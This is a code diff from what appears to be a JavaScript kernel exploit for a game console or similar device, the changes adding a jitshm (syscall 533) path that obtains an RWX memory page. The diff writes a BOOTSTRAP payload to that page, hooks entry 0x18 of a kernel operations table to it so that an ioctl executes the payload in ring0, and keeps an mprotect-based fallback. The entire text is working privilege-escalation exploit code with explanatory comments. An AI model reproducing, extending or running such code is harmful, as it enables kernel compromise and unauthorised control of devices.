@@ -2220,9 +2220,38 @@ say("[17c] surf-probes-done -- entering apm-preflight");
   let widened = rights;
   if (Math.floor(widened / 0x200) % 2 === 0) widened += 0x200;
 
+  // --- [5-jit] jitshm_create(533) path (run24) ---
+  // Breaks the 14.04 chicken-and-egg: mprotect(hostPage,RWX) needs BOOTSTRAP to have
+  // already patched the kernel, but BOOTSTRAP needs a writable+executable page to live at.
+  // jitshm gives an RWX page from userland without touching the kernel, so we write
+  // BOOTSTRAP there and hook ftab[0x18] to it -- the ioctl dispatch then executes BOOTSTRAP
+  // in ring0 without ever needing hostPage to be writable first.
+  let _jva = null, _jfd_exploit = -1;
+  if (is1404) { try {
+    const _jname2 = cstr("jit0x");
+    if (STATE.stubs && STATE.stubs[533]) {
+      _jfd_exploit = host().callAddr(STATE.stubs[533], [_jname2.at, 0x10000, 0]).i32;
+    }
+    if (_jfd_exploit < 0) _jfd_exploit = sc(533, _jname2.at, 0x10000, 0).i32;
+    if (_jfd_exploit < 0) _jfd_exploit = sc(533, 0, 0x10000, 0).i32;
+    if (_jfd_exploit >= 0) {
+      const _jmm2 = sc(S.mmap, 0, 0x10000, 7, 1, _jfd_exploit, 0);
+      const _jlo2 = _jmm2.lo >>> 0;
+      if (_jlo2 !== 0xffffffff && _jlo2 !== 0) {
+        _jva = v(_jlo2, _jmm2.hi >>> 0);
+        say("[5-jit] RWX page at 0x" + _jlo2.toString(16) + " fd=" + _jfd_exploit + " -- jitshm path ACTIVE");
+      } else {
+        say("[5-jit] mmap failed e=" + host().errno() + " -- using hostFree path");
+        sc(S.close, _jfd_exploit); _jfd_exploit = -1;
+      }
+    } else {
+      say("[5-jit] sc(533) fd=" + _jfd_exploit + " e=" + host().errno() + " -- using hostFree path");
+    }
+  } catch(e) { say("[5-jit] ex: " + e.message); } }
+
   const wRights = alloc(16); wRights.dv.setUint32(0, widened >>> 0, true);
   const wTable = alloc(16); pokeAt(wTable, 0, ftab.at);
-  pokeAt(ftab, 0x18, hostFree);
+  pokeAt(ftab, 0x18, _jva !== null ? _jva : hostFree);
 
   const r3 = shot.take(function (c) {
     c.put(plus(here, 0x5c), wRights.at, 4);
@@ -2231,9 +2260,6 @@ say("[17c] surf-probes-done -- entering apm-preflight");
   say("[5] widen and hook: " + (r3 === null ? ("null -- " + shot.why) : r3));
   if (!ran(r3)) { say("    chain did not run -- kernel untouched"); STATE.retry = true; return false; }
 
-  if (sc(S.mprotect, hostPage, 0x1000, 7).i32 !== 0) {
-    say("    page did not turn writable -- not calling into it"); return false;
-  }
   const boot = unhex(BOOTSTRAP);
   if (K.anchor === 0xe6c30) {
     for (let bi = 0; bi < boot.length - 6; bi++) {
@@ -2245,9 +2271,29 @@ say("[17c] surf-probes-done -- entering apm-preflight");
     }
   }
 
-  wrbuf(hostFree, boot);
-  if (!sameBytes(rdbuf(hostFree, boot.length), boot)) {
-    say("    bootstrap did not stick"); return false;
+  // [5c] jitshm path: write BOOTSTRAP to the already-RWX jitshm page.
+  // If that fails (mmap returned a bad VA or write-verify fails), fall back to
+  // hostFree and re-hook the ops table so the ioctl still lands correctly.
+  if (_jva !== null) {
+    wrbuf(_jva, boot);
+    if (!sameBytes(rdbuf(_jva, boot.length), boot)) {
+      say("[5c] jitshm write verify failed -- falling back to hostFree");
+      pokeAt(ftab, 0x18, hostFree);
+      const _r3b = shot.take(function(c) { c.put(plus(file, 0x08), wTable.at, 8); });
+      say("[5c] fallback re-hook: " + (_r3b === null ? ("null -- " + shot.why) : _r3b));
+      _jva = null;
+    } else {
+      say("[5c] BOOTSTRAP written to jitshm RWX page 0x" + (_jva.low >>> 0).toString(16));
+    }
+  }
+  if (_jva === null) {
+    if (sc(S.mprotect, hostPage, 0x1000, 7).i32 !== 0) {
+      say("    page did not turn writable -- not calling into it"); return false;
+    }
+    wrbuf(hostFree, boot);
+    if (!sameBytes(rdbuf(hostFree, boot.length), boot)) {
+      say("    bootstrap did not stick"); return false;
+    }
   }
 
   const m1 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
